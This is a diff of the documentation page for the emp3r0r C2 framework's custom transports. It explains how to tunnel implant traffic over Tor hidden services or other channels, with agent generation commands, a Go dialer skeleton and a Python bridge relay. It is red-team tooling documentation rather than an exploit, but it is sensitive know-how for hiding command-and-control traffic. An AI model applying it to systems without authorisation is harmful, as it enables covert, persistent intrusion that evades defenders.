@@ -1,401 +1,119 @@
-# Custom C2 transports
+# Custom C2 Transports
 
-A custom transport carries agent↔C2 traffic over any reliable byte stream:
-Tor, DNS, SMB, a cloud drive, a chat service, or a protocol you control. The C2
-protocol, authentication, jobs, modules, and file transfers stay unchanged.
-Only the pipe between the agent and the C2 changes.
+A custom transport carries agent-to-C2 traffic over any reliable, ordered, full-duplex byte stream (Tor, DNS, SMB, cloud APIs, or custom protocols) without changing C2 authentication, encryption, modules, or file transfers.
 
-A custom transport has two parts:
+| Part | Runs on | Purpose |
+| :--- | :--- | :--- |
+| Agent dialer | Agent | Opens the custom wire and returns a raw byte stream |
+| Bridge | C2 host | Accepts that wire and relays each stream to the C2 Unix socket (`bridge.sock`) |
 
-| Part         | Runs on           | Purpose                                              |
-| ------------ | ----------------- | ---------------------------------------------------- |
-| Agent dialer | The agent         | Opens the custom wire and returns a byte stream      |
-| Bridge       | The operator host | Accepts that wire and forwards each stream to the C2 |
+Because the bridge is an external process (written in any language) connecting to `<workspace>/bridge.sock`, adding or changing a transport never requires rebuilding or restarting the C2. Multiple bridges and per-agent transports can run simultaneously. Built-in `http_poll`, `h2conn`, and `quic` modes do not use a bridge.
 
-The agent side is compiled into the agent. The bridge is a separate process and
-can be written in any language. It connects to the running C2 over a local Unix
-socket, so adding or changing a transport does not require rebuilding or
-restarting the C2.
+## Tor quick start (reference transport)
 
-The built-in `http_poll`, `h2conn`, and `quic` transports work as before and do
-not need a bridge.
+1. **C2 bridge socket**: the C2 always listens on `~/.emp3r0r/bridge.sock` (override via `"bridge_socket"` in `emp3r0r.json`).
+2. **Start the Tor bridge** (must run as the same UID as the C2):
+   ```bash
+   cd core && go run ./transports/tor/bridge --listen 127.0.0.1:8080 --c2-socket "$HOME/.emp3r0r/bridge.sock"
+   ```
+3. **Publish a Tor hidden service** pointing at `127.0.0.1:8080` (`HiddenServiceDir /var/lib/tor/c2/`, `HiddenServicePort 80 127.0.0.1:8080`) and read `/var/lib/tor/c2/hostname`.
+4. **Generate the agent** (Go agents need `with_transport_tor`; C2 needs no extra tag):
+   ```bash
+   # Go agent (console)
+   generate --type linux_executable --arch amd64 --agent-tags 'with_transport_tor' --cc abcdefghijklmnop.onion:80 --c2-channel-mode tor --allow-custom-transport --transport-option socks5=127.0.0.1:9050
 
-## Before you start
+   # C agent (console)
+   generate_c --type linux_glibc --arch amd64 --cc abcdefghijklmnop.onion:80 --transport tor --transport-option socks5=127.0.0.1:9050
+   ```
 
-- The C2 is installed and running.
-- You can write a small agent transport in Go, or use the supplied Tor dialer.
-- For Tor, the agent host can reach a SOCKS5 proxy provided by Tor, and the C2
-  host can publish a Tor hidden service.
+`--allow-custom-transport` is required for Go modes outside `http_poll`, `h2conn`, and `quic`. Custom modes pass `--cc` verbatim without HTTP scheme normalization, TLS certificate updates, or HTTP preflight.
 
-## Tor quick start
+## Writing a custom transport
 
-Tor is the reference custom transport. It is not included in the default agent; compile it
-with `with_transport_tor`.
+### Go agent dialer (`core/pkg/agenttransport`)
 
-### 1. Start the C2
-
-The C2 always listens on a local bridge socket. The default is
-`<workspace>/bridge.sock`, usually `~/.emp3r0r/bridge.sock`.
-
-To use another path, set `bridge_socket` in `emp3r0r.json`:
-
-```json
-{
-  "bridge_socket": "/run/user/1000/c2-bridge.sock"
-}
-```
-
-### 2. Start the Tor bridge
-
-The bridge listens on a local TCP port. Tor forwards the hidden service to that
-port, and the bridge forwards each connection to the C2 socket:
-
-```bash
-cd core
-go run ./transports/tor/bridge --listen 127.0.0.1:8080 --c2-socket "$HOME/.emp3r0r/bridge.sock"
-```
-
-The bridge and the C2 must run as the same user.
-
-### 3. Publish the hidden service
-
-Point Tor at the bridge port:
-
-```text
-HiddenServiceDir /var/lib/tor/c2/
-HiddenServicePort 80 127.0.0.1:8080
-```
-
-Reload Tor and read the generated hostname from
-`/var/lib/tor/c2/hostname`.
-
-### 4. Build an agent with the Tor dialer
-
-With the builder:
-
-```bash
-python3 core/build.py --build --agent-tags 'with_transport_tor'
-```
-
-Or with the installer:
-
-```bash
-./install.py --prebuilt-agents --agent-tags 'with_transport_tor'
-```
-
-Only the agent needs this tag. The C2 binary does not.
-
-### 5. Generate the agent
-
-Select `tor` as the channel mode and pass the agent's SOCKS5 proxy:
-
-```text
-generate --type linux_executable --arch amd64 --cc abcdefghijklmnop.onion:80 --c2-channel-mode tor --allow-custom-transport --transport-option socks5=127.0.0.1:9050
-```
-
-`--allow-custom-transport` is required because `tor` is not built into the C2.
-The transport name must match the agent dialer and the bridge.
-
-For a custom channel, the C2 treats `--cc` as an opaque address. It does not add
-an HTTP scheme, change TLS certificates, or run the HTTP preflight check.
-
-### 6. Verify
-
-The agent should appear in the C2 after it dials the onion service. If it does
-not:
-
-- confirm the hidden service is reachable and forwards to the bridge port;
-- confirm the bridge is running as the C2 user;
-- confirm the agent has a live SOCKS5 proxy at `socks5`;
-- confirm the agent was built with `with_transport_tor`;
-- confirm the transport name is `tor` in the agent config and the bridge.
-
-## Write your own transport
-
-### Agent dialer
-
-The public interface is `core/pkg/agenttransport`:
-
-```go
-type Target struct {
-    Address string
-    Proxy   string
-    Options map[string]string
-}
-
-type Dialer interface {
-    Name() string
-    Dial(ctx context.Context, target Target) (io.ReadWriteCloser, error)
-}
-
-func Register(d Dialer)
-```
-
-`Address` comes from the agent's `cc_address` and is not modified for custom
-transports. `Proxy` is the generic `c2_transport_proxy` value. `Options` comes
-from `transport_options`.
-
-A minimal dialer:
+Implement `Dialer` and register it in `init()`, then blank-import it behind a `//go:build with_<name>` file in `core/cmd/agent/`:
 
 ```go
 package mytransport
 
 import (
-    "context"
-    "io"
+	"context"
+	"io"
 
-    "github.com/jm33-m0/emp3r0r/core/pkg/agenttransport"
+	"github.com/jm33-m0/emp3r0r/core/pkg/agenttransport"
 )
-
-const Name = "mytransport"
 
 type dialer struct{}
 
-func (dialer) Name() string { return Name }
-
-func (dialer) Dial(ctx context.Context, target agenttransport.Target) (io.ReadWriteCloser, error) {
-    return openMyWire(ctx, target.Address, target.Options)
+func (dialer) Name() string { return "mytransport" }
+func (dialer) Dial(ctx context.Context, t agenttransport.Target) (io.ReadWriteCloser, error) {
+	return openMyWire(ctx, t.Address, t.Options)
 }
-
-func init() {
-    agenttransport.Register(dialer{})
-}
+func init() { agenttransport.Register(dialer{}) }
 ```
 
-Compile the dialer into the agent with a build tag and a blank import in
-`core/cmd/agent/`:
+The dialer receives `Target{Address, Proxy, Options}` and must return an ordered, full-duplex byte stream that respects context cancellation and propagates EOF/close without mutating bytes. Multiple dialers can be compiled into one Go agent by combining `--agent-tags`.
 
-```go
-//go:build with_mytransport
+### C agent provider
 
-package main
+Create `core/c_agent/src/transport/transport_<name>.c` (see `transport_tor.c`), implement `c2_transport_create()`, `c2_transport_name()`, and the `include/transport.h` stream operations reading `cfg->cc_address` and `c2_agent_config_option(cfg, "key")`, then build with `TRANSPORT=<name>` or `generate_c --transport <name> --transport-option key=value`. A C binary links one transport provider at build time.
 
-import _ "example.com/my-c2/transports/mytransport"
-```
+### C2 bridge contract
 
-Then build with the tag:
-
-```bash
-python3 core/build.py --build --agent-tags 'with_mytransport'
-```
-
-The dialer must:
-
-- return a reliable, ordered, full-duplex byte stream;
-- propagate EOF and close;
-- respect context cancellation;
-- pass bytes through without parsing, decrypting, or changing them.
-
-`http_poll`, `h2conn`, and `quic` implement the same interface. HTTP-specific
-settings stay inside the HTTP dialers and are not part of the custom interface.
-
-### C2 bridge
-
-For each logical agent stream, the bridge must:
-
-1. connect to the C2 bridge socket;
-2. write a preface;
-3. pump raw bytes in both directions until either side closes.
-
-The preface is:
+For each logical agent stream, connect to `bridge.sock`, write a preface, and pump raw bytes bidirectionally until EOF:
 
 ```text
-u32_be(header_length) || UTF-8 JSON header || raw byte stream
+u32_be(header_length) || UTF-8 JSON header (<= 4096 bytes) || raw byte stream
 ```
-
-The JSON header is bounded at 4096 bytes:
 
 ```json
-{
-  "version": 1,
-  "transport": "mytransport",
-  "remote": "203.0.113.9:53000",
-  "stream": "optional-opaque-id",
-  "options": {}
-}
+{"version": 1, "transport": "mytransport", "remote": "203.0.113.9:53000", "stream": "optional-id", "options": {}}
 ```
 
-| Field       | Required | Meaning                                          |
-| ----------- | -------- | ------------------------------------------------ |
-| `version`   | yes      | Preface version; currently `1`                   |
-| `transport` | yes      | Lower-case transport name shared with the dialer |
-| `remote`    | no       | Agent address for logs; omit if unknown          |
-| `stream`    | no       | Opaque bridge-side stream identifier             |
-| `options`   | no       | Reserved for bridge/C2 diagnostics               |
+`version` (`1`) and lowercase `transport` are required; `remote`, `stream`, and `options` are optional. Do not add framing after the preface.
 
-After the preface, the connection is a raw byte pipe. Do not add another
-framing layer.
+Go bridges can use `core/pkg/transportbridge` (`ServeTCP`, `Serve`, `Relay`):
 
-Minimal Python bridge:
+```go
+err := transportbridge.ServeTCP(ctx, "127.0.0.1:8080", transportbridge.Config{
+	Transport: "mytransport",
+	C2Socket:  "/home/me/.emp3r0r/bridge.sock",
+})
+```
+
+Minimal Python bridge handler:
 
 ```python
 import json, socket, struct, threading
 
 def pump(src, dst):
     try:
-        while True:
-            data = src.recv(65536)
-            if not data:
-                break
+        while data := src.recv(65536):
             dst.sendall(data)
         dst.shutdown(socket.SHUT_WR)
     finally:
-        src.close()
-        dst.close()
+        src.close(); dst.close()
 
 def handle(agent, c2_socket, transport, remote):
     c2 = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
     c2.connect(c2_socket)
-    header = json.dumps({
-        "version": 1,
-        "transport": transport,
-        "remote": remote,
-    }).encode()
-    c2.sendall(struct.pack(">I", len(header)) + header)
+    hdr = json.dumps({"version": 1, "transport": transport, "remote": remote}).encode()
+    c2.sendall(struct.pack(">I", len(hdr)) + hdr)
     threading.Thread(target=pump, args=(agent, c2), daemon=True).start()
     pump(c2, agent)
 ```
 
-For message-oriented media, concatenate messages in order on reads and split on
-writes; the C2 sees a byte stream.
+## Constraints and troubleshooting
 
-### Go bridge library
+- Use one bridge Unix connection per logical stream, running as the same UID as the C2.
+- Custom transports carry ciphertext only (TOFU, session re-keying, and operator isolation still run above the pipe). P2P mesh is not supported over a custom C2 transport, and KCP is mesh-only.
 
-`core/pkg/transportbridge` implements the bridge contract:
-
-```go
-import "github.com/jm33-m0/emp3r0r/core/pkg/transportbridge"
-
-err := transportbridge.ServeTCP(ctx, "127.0.0.1:8080", transportbridge.Config{
-    Transport: "mytransport",
-    C2Socket:  "/home/me/.emp3r0r/bridge.sock",
-})
-```
-
-`Serve` and `Relay` are also exported. The Tor bridge command is a complete
-reference implementation.
-
-### C agent
-
-The C agent uses the same bridge and the same wire. A transport provider is one
-build-time file, `core/c_agent/src/transport/transport_<name>.c`. The shipped
-Tor provider is the reference.
-
-Generate a Tor C agent with the normal C generator:
-
-```text
-generate_c --cc abcdefghijklmnop.onion:80 --type linux_glibc --transport tor --transport-option socks5=127.0.0.1:9050
-```
-
-For a manual build, select the provider and supply the generated config source:
-
-```bash
-make -C core/c_agent agent TRANSPORT=tor CONFIG_SRC=/path/to/config_embedded.c
-```
-
-To add your own provider:
-
-1. Create `core/c_agent/src/transport/transport_<name>.c`.
-2. Implement `c2_transport_create()`, `c2_transport_name()`, and the stream
-   operations from `include/transport.h`.
-3. Read the endpoint from `cfg->cc_address` and custom settings with
-   `c2_agent_config_option(cfg, "key")`.
-4. Build with `TRANSPORT=<name>`.
-5. Generate with `--transport <name>`, adding `--transport-option key=value` as needed.
-
-The provider returns the raw byte stream only. `SecureConn`, authentication,
-routing, jobs, and files are handled above it, exactly as on the Go agent. The
-C agent does not load transports at runtime; rebuild it when the wire changes.
-
-## Configuration reference
-
-### C2
-
-| Setting         | Meaning                                                                                       |
-| --------------- | --------------------------------------------------------------------------------------------- |
-| `bridge_socket` | Unix socket for custom transport streams; defaults to `bridge.sock` in the operator workspace |
-
-The bridge listener always starts with the C2.
-
-### Agent
-
-| Setting             | Meaning                                       |
-| ------------------- | --------------------------------------------- |
-| `c2_channel_mode`   | Transport name; selects the registered dialer |
-| `cc_address`        | Opaque address passed to the dialer           |
-| `transport_options` | Map of transport-specific strings             |
-
-Generated with the console:
-
-```text
-generate ... --c2-channel-mode <name> --allow-custom-transport --transport-option key=value [--transport-option key=value ...]
-```
-
-`--allow-custom-transport` is required for any mode that is not `http_poll`,
-`h2conn`, or `quic`.
-
-### Built-in modes
-
-These do not use a bridge:
-
-- `http_poll`: HTTP polling, including HTTPS and the malleable profile;
-- `h2conn`: HTTP/2 duplex;
-- `quic`: QUIC with the per-build static key.
-
-KCP is a P2P mesh transport only. It cannot be selected as a C2 channel.
-
-## Multiple custom transports
-
-The C2 bridge socket accepts any number of bridge processes. Each bridge names
-its transport in the IPC preface, but the C2 does not route by that name: it
-simply hands each stream to the normal dispatcher. Run one bridge per wire or
-endpoint, and point each agent at the matching address.
-
-Different agents can use different transports at the same time. Each agent
-config carries one `c2_channel_mode`, so an agent picks exactly one wire:
-
-```text
-# Agent A: Tor
-generate ... --cc abcdef.onion:80 --c2-channel-mode tor --allow-custom-transport --transport-option socks5=127.0.0.1:9050
-
-# Agent B: another custom wire
-generate ... --cc my-zone --c2-channel-mode mydns --allow-custom-transport --transport-option key=value
-```
-
-A Go agent may carry several dialers in one binary by combining build tags:
-
-```bash
-python3 core/build.py --build --agent-tags 'with_transport_tor with_transport_mydns'
-```
-
-The dialer is selected per generated agent with `--c2-channel-mode`.
-
-A C agent links one `TRANSPORT` provider per binary. To run multiple custom
-transports on C agents, build one C agent per wire and let each use its own
-provider and channel mode. One C binary with several selectable providers is
-not currently supported.
-
-## Constraints
-
-- The wire must be a reliable, ordered, full-duplex byte stream.
-- Use one bridge IPC connection per logical stream.
-- Run the bridge as the same user as the C2. On Linux the C2 checks the peer
-  UID.
-- Custom transports carry ciphertext only. The C2 still authenticates agents,
-  enforces TOFU, re-keys sessions, and applies operator policy.
-- A custom agent dialer is trusted code inside the agent.
-- P2P mesh is not supported together with a custom C2 transport.
-- The transport is selected when the agent is generated. Changing it requires
-  generating a new agent.
-
-## Troubleshooting
-
-| Symptom                            | Check                                                                                        |
-| ---------------------------------- | -------------------------------------------------------------------------------------------- |
-| `unknown transport "x"`            | The agent was built without the matching dialer tag                                          |
-| `invalid c2-channel-mode`          | Add `--allow-custom-transport`                                                               |
-| `bridge path ... is not a socket`  | Remove the stale regular file or fix `bridge_socket`                                         |
-| `bridge peer uid ...`              | Run the bridge as the same user as the C2                                                    |
-| `invalid preface`                  | Header length, JSON, version, or transport name is invalid                                   |
-| Agent connects but never checks in | Start the C2 before the bridge; verify the wire reaches the bridge; check the dialer options |
-| HTTP preflight seems skipped       | Expected: custom modes do not run HTTP preflight                                             |
+| Symptom | Check |
+| :--- | :--- |
+| `unknown transport "x"` | Agent was built without the matching `with_transport_*` tag or `TRANSPORT=` provider. |
+| `invalid c2-channel-mode` | Pass `--allow-custom-transport`. |
+| `bridge path ... is not a socket` | Remove stale file or fix `bridge_socket` in `emp3r0r.json`. |
+| `bridge peer uid ...` | Run the bridge as the same user as the C2. |
+| `invalid preface` | Verify 4-byte big-endian length, JSON syntax, `version: 1`, and lowercase `transport`. |
+| Connects but never checks in | Confirm C2 started before bridge, wire reaches bridge, and dialer options match. |
